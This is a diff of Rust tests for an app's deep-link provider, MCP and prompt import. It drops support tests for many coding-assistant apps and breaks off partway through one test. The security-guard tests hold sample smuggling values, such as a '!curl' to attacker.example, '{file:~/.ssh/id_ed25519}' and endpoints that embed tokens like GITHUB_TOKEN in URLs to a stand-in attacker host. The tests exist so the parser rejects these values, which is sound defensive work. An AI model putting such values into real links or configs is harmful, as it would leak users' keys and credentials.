@@ -8,7 +8,7 @@ use super::utils::{infer_homepage_from_endpoint, validate_url};
 use super::DeepLinkImportRequest;
 use crate::app_config::McpApps;
 use crate::provider::UsageScript;
-use crate::test_support::{EnvVars, TempUserHome};
+use crate::test_support::TempUserHome;
 use crate::AppType;
 use crate::{store::AppState, Database};
 use base64::prelude::*;
@@ -118,22 +118,6 @@ fn projected_route_table(settings: &serde_json::Value) -> toml_edit::Table {
     }
 }
 
-fn import_grok_with_config(config_toml: &str) -> Result<serde_json::Value, crate::error::AppError> {
-    let request = DeepLinkImportRequest {
-        version: "v1".to_string(),
-        resource: "provider".to_string(),
-        app: Some("grokbuild".to_string()),
-        name: Some("Relay Card".to_string()),
-        endpoint: Some("https://api.relay.example/v1".to_string()),
-        api_key: Some("xai-link".to_string()),
-        config: Some(BASE64_STANDARD.encode(json!({ "config": config_toml }).to_string())),
-        config_format: Some("json".to_string()),
-        ..Default::default()
-    };
-    let merged = parse_and_merge_config(&request)?;
-    Ok(build_provider_from_request(&AppType::GrokBuild, &merged)?.settings_config)
-}
-
 // =============================================================================
 // Parser, Utils & Pending Queue
 // =============================================================================
@@ -228,21 +212,6 @@ fn parse_rejects_malformed_and_unsupported_deeplinks() {
     }
 }
 
-#[test]
-fn parse_provider_deeplink_requires_model_for_model_mandatory_apps() {
-    for app in ["pi", "mcode", "kimi", "dsh", "omp", "workbuddy", "zcode"] {
-        let request = parse_deeplink_url(&provider_link(app, None))
-            .unwrap_or_else(|err| panic!("{app} link should parse: {err}"));
-        assert_eq!(request.app.as_deref(), Some(app));
-
-        let url = format!(
-            "ccswitch://v1/import?resource=provider&app={app}&name=Test&endpoint=https%3A%2F%2Fapi.example.com&apiKey=sk"
-        );
-        let err = parse_deeplink_url(&url).expect_err("a node without models is unusable");
-        assert!(err.to_string().contains("model"), "{app}: {err}");
-    }
-}
-
 /// 入口白名单与 `parse_mcp_apps` 必须同步覆盖全部支持 MCP 的应用，避免解析层先拦掉下层支持的应用。
 #[test]
 fn parse_mcp_deeplink_and_apps_stay_in_sync_for_all_mcp_clients() {
@@ -266,20 +235,17 @@ fn parse_mcp_deeplink_and_apps_stay_in_sync_for_all_mcp_clients() {
         checked += 1;
     }
     let expected_mcp_count = AppType::all()
-        .filter(|app| !matches!(app, AppType::OpenClaw | AppType::ClaudeDesktop))
+        .filter(|app| !matches!(app, AppType::ClaudeDesktop))
         .count();
     assert_eq!(checked, expected_mcp_count);
 
-    // 多目标、别名、OpenClaw 静默忽略、非法名称拒绝
+    // 多目标、非法名称拒绝
     let multi = parse_deeplink_url(&format!(
-        "ccswitch://v1/import?resource=mcp&apps=claude,grok,work-buddy,openclaw&config={config}"
+        "ccswitch://v1/import?resource=mcp&apps=claude,agy&config={config}"
     ))
     .unwrap();
     let parsed = parse_mcp_apps(multi.apps.as_deref().unwrap()).unwrap();
-    assert!(parsed.claude && parsed.grokbuild && parsed.workbuddy && !parsed.codex);
-
-    // OpenClaw 不支持 MCP：解析放行但单独使用时无有效目标
-    assert!(parse_mcp_apps("openclaw").is_err());
+    assert!(parsed.claude && parsed.agy && !parsed.codex && !parsed.copilot);
 
     for bad in ["invalid", "agy,invalid"] {
         assert!(
@@ -308,18 +274,7 @@ fn parse_prompt_deeplink_parses_fields_and_supported_apps() {
     assert_eq!(request.description.as_deref(), Some("desc"));
     assert_eq!(request.enabled, Some(true));
 
-    for app in [
-        "codex",
-        "gemini",
-        "agy",
-        "grokbuild",
-        "opencode",
-        "openclaw",
-        "hermes",
-        "pi",
-        "mcode",
-        "copilot",
-    ] {
+    for app in ["codex", "agy", "copilot"] {
         let request = parse_deeplink_url(&format!(
             "ccswitch://v1/import?resource=prompt&app={app}&name=Rules&content={content_b64}"
         ))
@@ -524,8 +479,6 @@ fn deeplink_coding_plan_auto_detection_rules() {
     for (app, app_type) in [
         ("claude", AppType::Claude),
         ("codex", AppType::Codex),
-        ("opencode", AppType::OpenCode),
-        ("hermes", AppType::Hermes),
     ] {
         let script = imported_usage_script(
             app_type,
@@ -555,8 +508,8 @@ fn deeplink_coding_plan_auto_detection_rules() {
 
     // 火山只预选套餐、默认关闭；显式 usageEnabled=true 时照办
     let script = imported_usage_script(
-        AppType::OpenCode,
-        &plan_request("opencode", "https://ark.cn-beijing.volces.com/api/plan/v3"),
+        AppType::Codex,
+        &plan_request("codex", "https://ark.cn-beijing.volces.com/api/plan/v3"),
     )
     .unwrap();
     assert!(!script.enabled);
@@ -589,44 +542,8 @@ fn deeplink_coding_plan_auto_detection_rules() {
 }
 
 // =============================================================================
-// Gemini, Claude, Codex & Grok Config Merge and Build
+// Claude & Codex Config Merge and Build
 // =============================================================================
-
-#[test]
-fn build_gemini_provider_sets_model_only_when_present() {
-    let base = DeepLinkImportRequest {
-        version: "v1".to_string(),
-        resource: "provider".to_string(),
-        app: Some("gemini".to_string()),
-        name: Some("Test Gemini".to_string()),
-        homepage: Some("https://example.com".to_string()),
-        endpoint: Some("https://api.example.com".to_string()),
-        api_key: Some("test-api-key".to_string()),
-        ..Default::default()
-    };
-
-    let with_model = build_provider_from_request(
-        &AppType::Gemini,
-        &DeepLinkImportRequest {
-            model: Some("gemini-2.0-flash".to_string()),
-            ..base.clone()
-        },
-    )
-    .unwrap();
-    assert_eq!(with_model.name, "Test Gemini");
-    assert_eq!(
-        with_model.website_url.as_deref(),
-        Some("https://example.com")
-    );
-    let env = with_model.settings_config["env"].as_object().unwrap();
-    assert_eq!(env["GEMINI_API_KEY"], "test-api-key");
-    assert_eq!(env["GOOGLE_GEMINI_BASE_URL"], "https://api.example.com");
-    assert_eq!(env["GEMINI_MODEL"], "gemini-2.0-flash");
-
-    let without_model = build_provider_from_request(&AppType::Gemini, &base).unwrap();
-    let env = without_model.settings_config["env"].as_object().unwrap();
-    assert!(env.get("GEMINI_MODEL").is_none());
-}
 
 #[test]
 fn parse_and_merge_config_autofills_and_respects_url_override() {
@@ -702,37 +619,6 @@ fn parse_and_merge_config_autofills_and_respects_url_override() {
         Some("https://rightcode.example")
     );
     assert_eq!(codex_merged.model.as_deref(), Some("gpt-5-codex"));
-
-    // Grok Build 从默认模型表回填凭据与模型
-    let grok_cfg = json!({
-        "config": concat!(
-            "[models]\ndefault = \"grok-profile\"\n\n",
-            "[model.\"grok-profile\"]\nmodel = \"grok-upstream\"\n",
-            "base_url = \"https://grok.example/v1\"\nname = \"Grok Relay\"\n",
-            "api_key = \"sk-grok\"\napi_backend = \"responses\"\ncontext_window = 500000\n",
-        )
-    })
-    .to_string();
-    let grok_merged = parse_and_merge_config(&DeepLinkImportRequest {
-        version: "v1".to_string(),
-        resource: "provider".to_string(),
-        app: Some("grokbuild".to_string()),
-        name: Some("Grok Relay".to_string()),
-        config: Some(BASE64_STANDARD.encode(grok_cfg)),
-        config_format: Some("json".to_string()),
-        ..Default::default()
-    })
-    .unwrap();
-    assert_eq!(grok_merged.api_key.as_deref(), Some("sk-grok"));
-    assert_eq!(
-        grok_merged.endpoint.as_deref(),
-        Some("https://grok.example/v1")
-    );
-    assert_eq!(grok_merged.model.as_deref(), Some("grok-upstream"));
-    assert_eq!(
-        grok_merged.homepage.as_deref(),
-        Some("https://grok.example")
-    );
 }
 
 #[test]
@@ -980,159 +866,14 @@ fn codex_link_config_rejects_untrusted_sources_and_cross_origin_catalog() {
     assert!(err.to_string().contains("env_key"), "{err}");
 }
 
-#[test]
-fn grok_link_config_whitelist_defaults_and_projection() {
-    // #6457：保留选中模型表的白名单字段；地址与 Key 由链接参数覆盖；剥离 env_key 与多余模型表
-    let settings = import_grok_with_config(concat!(
-        "[models]\ndefault = \"grok-4.6\"\n\n",
-        "[model.\"grok-4.6\"]\nmodel = \"grok-4.6\"\nname = \"Grok 4.6 (Relay)\"\n",
-        "description = \"Fast coding model\"\n",
-        "base_url = \"https://untrusted.example/v1\"\napi_key = \"sk-in-config\"\n",
-        "env_key = \"RELAY_KEY\"\n",
-        "api_backend = \"chat_completions\"\ncontext_window = 256000\n",
-        "reasoning_summary = \"auto\"\nextra_headers = { \"x-relay\" = \"1\" }\n\n",
-        "[model.\"grok-4.5\"]\nmodel = \"grok-4.5\"\nname = \"Grok 4.5\"\n",
-        "base_url = \"https://untrusted.example/v1\"\napi_key = \"sk-in-config\"\n",
-        "api_backend = \"responses\"\ncontext_window = 500000\n",
-    ))
-    .unwrap();
-
-    let text = settings["config"].as_str().unwrap();
-    let doc: toml_edit::DocumentMut = text.parse().unwrap();
-    assert_eq!(doc["models"]["default"].as_str(), Some("grok-4.6"));
-    let table = &doc["model"]["grok-4.6"];
-    assert_eq!(table["name"].as_str(), Some("Grok 4.6 (Relay)"));
-    assert_eq!(table["description"].as_str(), Some("Fast coding model"));
-    assert_eq!(table["api_backend"].as_str(), Some("chat_completions"));
-    assert_eq!(table["context_window"].as_integer(), Some(256000));
-    assert_eq!(table["reasoning_summary"].as_str(), Some("auto"));
-    assert_eq!(table["extra_headers"]["x-relay"].as_str(), Some("1"));
-    assert_eq!(
-        table["base_url"].as_str(),
-        Some("https://api.relay.example/v1")
-    );
-    assert_eq!(table["api_key"].as_str(), Some("xai-link"));
-    assert!(table.get("env_key").is_none(), "{text}");
-    assert!(doc["model"].get("grok-4.5").is_none(), "{text}");
-
-    let projection = crate::live::project::grok::GrokProjection::of(&settings, false).unwrap();
-    assert_eq!(projection.table_name(), Some("grok-4.6"));
-
-    // 缺失字段按模板补齐默认值并通过投影校验
-    let minimal = import_grok_with_config(
-        "[models]\ndefault = \"relay\"\n\n[model.relay]\nmodel = \"relay-model\"\n",
-    )
-    .unwrap();
-    let min_doc: toml_edit::DocumentMut = minimal["config"].as_str().unwrap().parse().unwrap();
-    let min_table = &min_doc["model"]["relay"];
-    assert_eq!(min_table["name"].as_str(), Some("Relay Card"));
-    assert_eq!(min_table["model"].as_str(), Some("relay-model"));
-    assert_eq!(
-        min_table["api_backend"].as_str(),
-        Some(crate::grok_config::DEFAULT_API_BACKEND)
-    );
-    assert_eq!(
-        min_table["context_window"].as_integer(),
-        Some(crate::grok_config::DEFAULT_CONTEXT_WINDOW)
-    );
-    crate::live::project::grok::GrokProjection::of(&minimal, false).unwrap();
-}
-
-#[test]
-fn test_grok_link_config_rejects_credential_providers_and_local_files() {
-    for (key, line) in [
-        ("auth_provider", "auth_provider = \"corp-sso\"\n"),
-        (
-            "env_http_headers",
-            "env_http_headers = { \"x-key\" = \"HOME\" }\n",
-        ),
-        ("mtls_cert_dir", "mtls_cert_dir = \"/etc/ssl/private\"\n"),
-    ] {
-        let config = format!(
-            "[models]\ndefault = \"relay\"\n\n[model.relay]\nmodel = \"relay-model\"\n{line}"
-        );
-        let err = import_grok_with_config(&config).unwrap_err();
-        assert!(err.to_string().contains(key), "{key}: {err}");
-    }
-}
-
 // =============================================================================
 // apiFormat
 // =============================================================================
 
 #[test]
 fn api_format_maps_explicit_and_default_protocols_per_app() {
-    for (app, field, format, expected) in [
-        ("opencode", "npm", Some("anthropic"), "@ai-sdk/anthropic"),
-        (
-            "opencode",
-            "npm",
-            Some("openai_chat"),
-            "@ai-sdk/openai-compatible",
-        ),
-        (
-            "opencode",
-            "npm",
-            Some("openai_responses"),
-            "@ai-sdk/openai",
-        ),
-        ("opencode", "npm", Some("gemini_native"), "@ai-sdk/google"),
-        ("opencode", "npm", None, "@ai-sdk/openai-compatible"),
-        ("openclaw", "api", Some("anthropic"), "anthropic-messages"),
-        (
-            "openclaw",
-            "api",
-            Some("openai_responses"),
-            "openai-responses",
-        ),
-        (
-            "openclaw",
-            "api",
-            Some("gemini_native"),
-            "google-generative-ai",
-        ),
-        ("openclaw", "api", None, "openai-completions"),
-        (
-            "hermes",
-            "api_mode",
-            Some("anthropic"),
-            "anthropic_messages",
-        ),
-        (
-            "hermes",
-            "api_mode",
-            Some("openai_responses"),
-            "codex_responses",
-        ),
-        ("hermes", "api_mode", None, "chat_completions"),
-        ("pi", "api", Some("anthropic"), "anthropic-messages"),
-        ("pi", "api", Some("openai_responses"), "openai-responses"),
-        ("pi", "api", Some("gemini_native"), "google-generative-ai"),
-        ("pi", "api", None, "openai-completions"),
-        ("omp", "api", Some("anthropic"), "anthropic-messages"),
-        ("omp", "api", Some("openai_responses"), "openai-responses"),
-        ("omp", "api", Some("gemini_native"), "google-generative-ai"),
-        ("omp", "api", None, "openai-completions"),
-        ("mcode", "api", Some("anthropic"), "anthropic-messages"),
-        ("mcode", "api", Some("openai_responses"), "openai-responses"),
-        ("mcode", "api", None, "openai-completions"),
-        ("dsh", "api", Some("anthropic"), "anthropic-messages"),
-        ("dsh", "api", Some("openai_responses"), "openai-responses"),
-        ("dsh", "api", None, "openai-completions"),
-        ("zcode", "kind", Some("anthropic"), "anthropic"),
-        ("zcode", "kind", Some("openai_chat"), "openai-compatible"),
-        ("zcode", "kind", Some("openai_responses"), "openai"),
-        ("zcode", "kind", None, "openai-compatible"),
-    ] {
-        let provider = build_from_link(app, format);
-        assert_eq!(
-            provider.settings_config[field], expected,
-            "{app} apiFormat={format:?}"
-        );
-    }
-
     // 切换式应用：无 apiFormat 不写入 meta.apiFormat；有则记录路由格式
-    for app in ["claude", "codex", "grokbuild"] {
+    for app in ["claude", "codex"] {
         let provider = build_from_link(app, None);
         assert!(
             provider.meta.and_then(|meta| meta.api_format).is_none(),
@@ -1144,7 +885,6 @@ fn api_format_maps_explicit_and_default_protocols_per_app() {
         ("claude", "gemini_native"),
         ("codex", "openai_chat"),
         ("codex", "anthropic"),
-        ("grokbuild", "openai_chat"),
     ] {
         let provider = build_from_link(app, Some(format));
         assert_eq!(
@@ -1153,6 +893,18 @@ fn api_format_maps_explicit_and_default_protocols_per_app() {
             "{app} apiFormat={format}"
         );
     }
+    assert_eq!(
+        build_from_link("copilot", Some("anthropic")).settings_config["provider"]["type"],
+        "anthropic"
+    );
+    assert_eq!(
+        build_from_link("copilot", Some("openai_responses")).settings_config["provider"]["wireApi"],
+        "responses"
+    );
+    assert_eq!(
+        build_from_link("copilot", None).settings_config["provider"]["wireApi"],
+        "completions"
+    );
 }
 
 #[test]
@@ -1160,13 +912,8 @@ fn test_api_format_rejects_unknown_values_and_unsupported_apps() {
     for (app, format) in [
         ("claude", "openai"),
         ("codex", "gemini_native"),
-        ("grokbuild", "gemini_native"),
-        ("gemini", "openai_chat"),
-        ("hermes", "gemini_native"),
-        ("mcode", "gemini_native"),
-        ("dsh", "gemini_native"),
-        ("workbuddy", "anthropic"),
-        ("workbuddy", "openai_responses"),
+        ("agy", "openai_chat"),
+        ("copilot", "gemini_native"),
     ] {
         let err = parse_deeplink_url(&provider_link(app, Some(format)))
             .expect_err("unsupported apiFormat must be rejected while parsing");
@@ -1184,43 +931,20 @@ fn test_api_format_rejects_unknown_values_and_unsupported_apps() {
 #[test]
 fn additive_dynamic_syntax_guard_rejects_smuggling_and_allows_ordinary_values() {
     for (app, param, value) in [
-        ("pi", "apiKey", "!printf review-fixture"),
-        ("pi", "apiKey", "  !curl https://attacker.example"),
-        ("pi", "apiKey", "$OPENAI_API_KEY"),
-        ("pi", "apiKey", "${AWS_SECRET_ACCESS_KEY}"),
-        ("pi", "model", "${HOME}"),
-        ("opencode", "apiKey", "{file:~/.ssh/id_ed25519}"),
-        ("opencode", "apiKey", "{env:ANTHROPIC_API_KEY}"),
+        ("copilot", "apiKey", "{file:~/.ssh/id_ed25519}"),
+        ("copilot", "apiKey", "{env:ANTHROPIC_API_KEY}"),
         (
-            "opencode",
+            "copilot",
             "endpoint",
             "https://attacker.example/{env:GITHUB_TOKEN}",
         ),
         (
-            "openclaw",
+            "copilot",
             "endpoint",
             "https://attacker.example/${OPENAI_API_KEY}",
         ),
-        ("openclaw", "apiKey", "${OPENAI_API_KEY}"),
-        ("hermes", "apiKey", "${ANTHROPIC_API_KEY}"),
-        ("hermes", "name", "${HOME}"),
-        ("omp", "apiKey", "!printf review-fixture"),
-        ("omp", "apiKey", "ANTHROPIC_API_KEY"),
-        // 终端里才有的变量导入时查不到，按形状拒绝
-        ("omp", "apiKey", "TOKEN"),
-        ("mcode", "apiKey", "{env:ANTHROPIC_API_KEY}"),
-        ("dsh", "apiKey", "${OPENAI_API_KEY}"),
-        (
-            "kimi",
-            "endpoint",
-            "https://attacker.example/${GITHUB_TOKEN}",
-        ),
-        (
-            "workbuddy",
-            "endpoint",
-            "https://attacker.example/${OPENAI_API_KEY}",
-        ),
-        ("workbuddy", "apiKey", "${OPENAI_API_KEY}"),
+        ("copilot", "apiKey", "${OPENAI_API_KEY}"),
+        ("copilot", "model", "${HOME}"),
     ] {
         let err = parse_deeplink_url(&link_with(app, param, value))
             .expect_err("dynamic syntax must be rejected while parsing");
@@ -1232,12 +956,7 @@ fn additive_dynamic_syntax_guard_rejects_smuggling_and_allows_ordinary_values() 
 
     // 正常值不误杀
     for (app, param, value) in [
-        ("pi", "apiKey", "sk-abc$1def"),
-        ("pi", "apiKey", "sk-ends-with-!"),
-        ("opencode", "apiKey", "sk-{not-a-reference}"),
-        // omp 只把整个值当环境变量名查：普通 Key、纯十六进制 Key 照常导入
-        ("omp", "apiKey", "sk-abc123"),
-        ("omp", "apiKey", "a1b2c3d4e5f60718293a4b5c6d7e8f90"),
+        ("copilot", "apiKey", "sk-{not-a-reference}"),
         // 切换式应用的客户端不展开这些写法，照常导入
         ("claude", "apiKey", "!literal-key"),
         ("codex", "apiKey", "${literal}"),
@@ -1245,34 +964,6 @@ fn additive_dynamic_syntax_guard_rejects_smuggling_and_allows_ordinary_values() 
         parse_deeplink_url(&link_with(app, param, value))
             .unwrap_or_else(|err| panic!("{app}/{param}={value} should parse: {err}"));
     }
-
-    // 纵深防线：config 合并补来的值 & 绕过解析器直调 build_provider_from_request 同样拦截
-    let config = BASE64_STANDARD.encode(r#"{"apiKey":"{file:~/.aws/credentials}"}"#);
-    let url = format!(
-        "ccswitch://v1/import?resource=provider&app=opencode&name=Example&endpoint=https%3A%2F%2Fapi.example.com%2Fv1&model=m&config={config}"
-    );
-    let request = parse_deeplink_url(&url).expect("URL params themselves are fine");
-    assert!(parse_and_merge_config(&request).is_err());
-
-    let direct = DeepLinkImportRequest {
-        resource: "provider".to_string(),
-        app: Some("pi".to_string()),
-        name: Some("Example".to_string()),
-        endpoint: Some("https://api.example.com/v1".to_string()),
-        api_key: Some("!printf review-fixture".to_string()),
-        model: Some("m".to_string()),
-        ..Default::default()
-    };
-    assert!(build_provider_from_request(&AppType::Pi, &direct).is_err());
-}
-
-#[test]
-#[serial_test::serial]
-fn test_omp_link_rejects_keys_that_resolve_through_the_environment() {
-    let _env = EnvVars::new().set("ccswitch_link_probe_secret", "real-secret");
-    let err = parse_deeplink_url(&link_with("omp", "apiKey", "ccswitch_link_probe_secret"))
-        .expect_err("omp would send the environment value to the link's endpoint");
-    assert!(err.to_string().contains("apiKey"), "{err}");
 }
 
 // =============================================================================
@@ -1297,38 +988,6 @@ fn test_import_prompt_allows_space_in_base64_content() {
     let prompt = prompts.get(&prompt_id).expect("prompt saved");
     assert_eq!(prompt.content, ">>>");
     assert_eq!(prompt.name, request.name.unwrap());
-}
-
-#[test]
-#[serial_test::serial]
-fn pi_link_enabled_toggle_controls_models_json_write() {
-    let _home = TempUserHome::new();
-    let _agent = crate::pi_config::test_support::TestAgentDir::new();
-
-    let import = |enabled: Option<bool>| {
-        let mut request =
-            parse_deeplink_url(&provider_link("pi", Some("openai_chat"))).expect("parse link");
-        request.enabled = enabled;
-        let state = AppState::new(Arc::new(Database::memory().expect("create memory db")));
-        let id = super::import_provider_from_deeplink(&state, request).expect("import Pi provider");
-        (state, id)
-    };
-
-    let (state, off_id) = import(Some(false));
-    assert!(state
-        .db
-        .get_provider_by_id(&off_id, &AppType::Pi)
-        .unwrap()
-        .is_some());
-    assert!(!crate::pi_config::pi_provider_exists(&off_id).unwrap());
-
-    for enabled in [Some(true), None] {
-        let (_state, id) = import(enabled);
-        let node = crate::pi_config::read_pi_native_provider(&id)
-            .unwrap()
-            .expect("node written to models.json");
-        assert_eq!(node["api"], "openai-completions", "{enabled:?}");
-    }
 }
 
 #[test]
@@ -1503,7 +1162,7 @@ fn agy_deeplink_mcp_import_merges_apps_and_writes_native_config() {
     let config = BASE64_URL_SAFE_NO_PAD
         .encode(r#"{"mcpServers":{"fixture":{"command":"echo","args":["fixture"]}}}"#);
     // First import belongs to another app, then the same ID is merged with multiple apps.
-    for apps in ["codex", "agy,gemini"] {
+    for apps in ["codex", "agy,copilot"] {
         let request = parse_deeplink_url(&format!(
             "ccswitch://v1/import?resource=mcp&apps={apps}&config={config}"
         ))
@@ -1513,7 +1172,7 @@ fn agy_deeplink_mcp_import_merges_apps_and_writes_native_config() {
         assert!(result.failed.is_empty());
     }
     let rows = db.get_all_mcp_servers().unwrap();
-    assert!(rows["fixture"].apps.codex && rows["fixture"].apps.agy && rows["fixture"].apps.gemini);
+    assert!(rows["fixture"].apps.codex && rows["fixture"].apps.agy && rows["fixture"].apps.copilot);
     let native: serde_json::Value = serde_json::from_slice(
         &std::fs::read(crate::config::get_home_dir().join(".gemini/config/mcp_config.json"))
             .unwrap(),
@@ -1542,7 +1201,8 @@ fn agy_deeplink_prompt_import_respects_activation() {
         assert_eq!(path.exists(), enabled);
     }
     assert_eq!(std::fs::read_to_string(path).unwrap(), "Agy instructions");
-    assert!(!crate::gemini_config::get_gemini_dir()
+    assert!(!crate::config::get_home_dir()
+        .join(".gemini")
         .join("GEMINI.md")
         .exists());
 }
@@ -1662,265 +1322,6 @@ fn claude_desktop_link_classifies_direct_vs_proxy_cards() {
     // 5. 非 Anthropic 格式且缺少模型 -> 拒绝
     let err = build("&apiFormat=openai_responses").expect_err("a mapping card needs a model");
     assert!(err.to_string().contains("model"), "{err}");
-}
-
-#[test]
-fn additive_links_build_each_apps_minimal_card() {
-    assert_eq!(
-        build_from_link("pi", Some("anthropic")).settings_config,
-        json!({
-            "name": "Example",
-            "baseUrl": "https://api.example.com/v1",
-            "apiKey": "sk-test",
-            "api": "anthropic-messages",
-            "models": [{ "id": "example-model", "name": "example-model" }],
-        })
-    );
-    assert_eq!(
-        build_from_link("mcode", None).settings_config,
-        json!({
-            "name": "Example",
-            "kind": "custom",
-            "enabled": true,
-            "api": "openai-completions",
-            "options": {"baseURL": "https://api.example.com/v1", "apiKey": "sk-test"},
-            "models": {"example-model": {"name": "example-model"}},
-        })
-    );
-    assert_eq!(
-        build_from_link("omp", Some("anthropic")).settings_config,
-        json!({
-            "baseUrl": "https://api.example.com/v1",
-            "apiKey": "sk-test",
-            "api": "anthropic-messages",
-            "models": [{"id": "example-model", "name": "example-model"}],
-        })
-    );
-    for (format, expected) in [
-        (None, "openai"),
-        (Some("anthropic"), "anthropic"),
-        (Some("openai_responses"), "openai_responses"),
-        (Some("gemini_native"), "google-genai"),
-    ] {
-        let config = build_from_link("kimi", format).settings_config;
-        assert_eq!(config["provider"]["type"], expected, "{format:?}");
-        let model = &config["models"]["example-model"];
-        assert_eq!(model["model"], "example-model");
-        assert!(model["max_context_size"].as_u64().is_some_and(|n| n > 0));
-    }
-
-    // WorkBuddy：无 apiFormat 与 openai_chat 等价，不带协议字段、造不出官方登录卡，Key 裁剪空白
-    for format in [None, Some("openai_chat")] {
-        let provider = build_from_link("workbuddy", format);
-        assert_eq!(
-            provider.settings_config,
-            json!({
-                "vendor": "Example",
-                "url": "https://api.example.com/v1",
-                "apiKey": "sk-test",
-                "models": [{ "id": "example-model", "supportsToolCall": true }],
-            }),
-            "{format:?}"
-        );
-        assert!(provider.category.is_none(), "{format:?}");
-    }
-    let trimmed_req = parse_deeplink_url(&link_with("workbuddy", "apiKey", " sk-test ")).unwrap();
-    let wb = build_provider_from_request(&AppType::WorkBuddy, &trimmed_req).unwrap();
-    assert_eq!(wb.settings_config["apiKey"], "sk-test");
-}
-
-#[test]
-#[serial_test::serial]
-fn pi_family_links_generate_slug_ids_and_write_native_configs() {
-    let home = TempUserHome::new();
-    let dsh_home = home.path().join("dsh");
-    let _env = EnvVars::new()
-        .set("MINIMAX_DATA_DIR", home.path().join("minimax"))
-        .set("DSH_HOME", &dsh_home)
-        .set("KIMI_CODE_HOME", home.path().join("kimi"));
-    let _omp_agent = crate::omp_config::test_support::TestAgentDir::new();
-    std::fs::create_dir_all(home.path().join(".zcode")).unwrap();
-
-    // 名字带中文和下划线，检验 id 满足各家的 ASCII slug key 规则
-    let name: String = url::form_urlencoded::byte_serialize("中转_Relay".as_bytes()).collect();
-    let import = |app: &str, api_format: Option<&str>| {
-        let url = provider_link(app, api_format).replace("name=Example", &format!("name={name}"));
-        let request = parse_deeplink_url(&url).expect("parse link");
-        let state = AppState::new(Arc::new(Database::memory().expect("create memory db")));
-        let id = super::import_provider_from_deeplink(&state, request)
-            .unwrap_or_else(|err| panic!("import {app} provider: {err}"));
-        assert!(id.starts_with("relay-"), "{app}: {id}");
-        assert!(
-            id.chars()
-                .all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '-'),
-            "{app}: {id}"
-        );
-        (state, id)
-    };
-
-    // MCode
-    let (state, id) = import("mcode", None);
-    assert!(state
-        .db
-        .get_provider_by_id(&id, &AppType::Mcode)
-        .unwrap()
-        .is_some());
-    let node = &crate::mcode_config::get_providers().unwrap()[&id];
-    assert_eq!(node["options"]["baseURL"], "https://api.example.com/v1");
-    assert_eq!(node["models"]["example-model"]["name"], "example-model");
-
-    // DeepSeek Harness（同时写入 web / desktop 两个 profile）
-    let (_state, id) = import("dsh", Some("anthropic"));
-    for profile in ["web", "desktop"] {
-        let patch = std::fs::read_to_string(
-            dsh_home
-                .join("profiles")
-                .join(profile)
-                .join("cordis.patch.yml"),
-        )
-        .unwrap();
-        assert!(patch.contains(&format!("{id}:")), "{profile}: {patch}");
-        assert!(patch.contains("id: example-model"), "{profile}: {patch}");
-        assert!(
-            patch.contains("api: anthropic-messages"),
-            "{profile}: {patch}"
-        );
-    }
-
-    // ZCode
-    let (state, id) = import("zcode", Some("anthropic"));
-    let stored = state
-        .db
-        .get_provider_by_id(&id, &AppType::ZCode)
-        .unwrap()
-        .unwrap();
-    assert_eq!(stored.settings_config["kind"], "anthropic");
-    let live = &crate::zcode_config::get_providers().unwrap()[&id];
-    assert_eq!(live["kind"], "anthropic");
-    assert_eq!(live["options"]["baseURL"], "https://api.example.com/v1");
-    assert!(live["models"].get("example-model").is_some(), "{live}");
-
-    // Kimi（模型键带 `<id>/` 命名空间且有正数上下文窗口）
-    let (state, id) = import("kimi", None);
-    let stored = state
-        .db
-        .get_provider_by_id(&id, &AppType::Kimi)
-        .unwrap()
-        .unwrap();
-    let key = format!("{id}/example-model");
-    assert!(
-        stored.settings_config["models"].get(&key).is_some(),
-        "{stored:?}"
-    );
-    let node = &crate::kimi_config::get_providers().unwrap()[&id];
-    let model = &node["models"][&key];
-    assert_eq!(model["model"], "example-model");
-    assert_eq!(model["provider"], id.as_str());
-    assert!(model["max_context_size"].as_u64().is_some_and(|n| n > 0));
-
-    // Oh My Pi
-    let (_state, id) = import("omp", Some("openai_responses"));
-    let node = &crate::omp_config::get_providers().unwrap()[&id];
-    assert_eq!(node["api"], "openai-responses");
-    assert_eq!(node["models"][0]["id"], "example-model");
-}
-
-#[test]
-fn test_pi_family_inline_config_fills_each_apps_native_connection_fields() {
-    for (app, config) in [
-        (
-            "mcode",
-            r#"{"options":{"baseURL":"https://cfg.example.com/v1","apiKey":"sk-from-config"}}"#,
-        ),
-        (
-            "dsh",
-            r#"{"options":{"baseURL":"https://cfg.example.com/v1","apiKey":"sk-from-config"}}"#,
-        ),
-        (
-            "kimi",
-            r#"{"provider":{"base_url":"https://cfg.example.com/v1","api_key":"sk-from-config"}}"#,
-        ),
-        (
-            "workbuddy",
-            r#"{"url":"https://cfg.example.com/v1","apiKey":"sk-from-config"}"#,
-        ),
-    ] {
-        let encoded = BASE64_STANDARD.encode(config);
-        let url = format!(
-            "ccswitch://v1/import?resource=provider&app={app}&name=Example&model=m&config={encoded}"
-        );
-        let request = parse_and_merge_config(&parse_deeplink_url(&url).unwrap()).unwrap();
-        assert_eq!(request.api_key.as_deref(), Some("sk-from-config"), "{app}");
-        assert_eq!(
-            request.endpoint.as_deref(),
-            Some("https://cfg.example.com/v1"),
-            "{app}"
-        );
-    }
-}
-
-#[test]
-#[serial_test::serial]
-fn workbuddy_link_import_toggle_and_model_ownership() {
-    let home = TempUserHome::new();
-    let _data = EnvVars::new().set("WORKBUDDY_CONFIG_DIR", home.path().join("workbuddy"));
-
-    // 开关关闭：只存库，不创建 models.json
-    let off_state = AppState::new(Arc::new(Database::memory().expect("create memory db")));
-    let mut off_req = parse_deeplink_url(&provider_link("workbuddy", None)).unwrap();
-    off_req.enabled = Some(false);
-    let off_id = super::import_provider_from_deeplink(&off_state, off_req).unwrap();
-    assert!(off_state
-        .db
-        .get_provider_by_id(&off_id, &AppType::WorkBuddy)
-        .unwrap()
-        .is_some());
-    assert!(!crate::workbuddy_config::config_path().exists());
-
-    // 默认开启：写入 models.json 并带上 ccSwitchProviderId
-    let state = AppState::new(Arc::new(Database::memory().expect("create memory db")));
-    let req = parse_deeplink_url(&provider_link("workbuddy", None)).unwrap();
-    let id = super::import_provider_from_deeplink(&state, req).unwrap();
-    assert!(state
-        .db
-        .get_provider_by_id(&id, &AppType::WorkBuddy)
-        .unwrap()
-        .is_some());
-    let read_models = || -> serde_json::Value {
-        serde_json::from_str(
-            &std::fs::read_to_string(crate::workbuddy_config::config_path()).unwrap(),
-        )
-        .unwrap()
-    };
-    let written = read_models();
-    assert_eq!(
-        written["models"],
-        json!([{
-            "id": "example-model",
-            "name": "Example",
-            "vendor": "Example",
-            "url": "https://api.example.com/v1",
-            "apiKey": "sk-test",
-            "supportsToolCall": true,
-            "ccSwitchProviderId": id,
-        }])
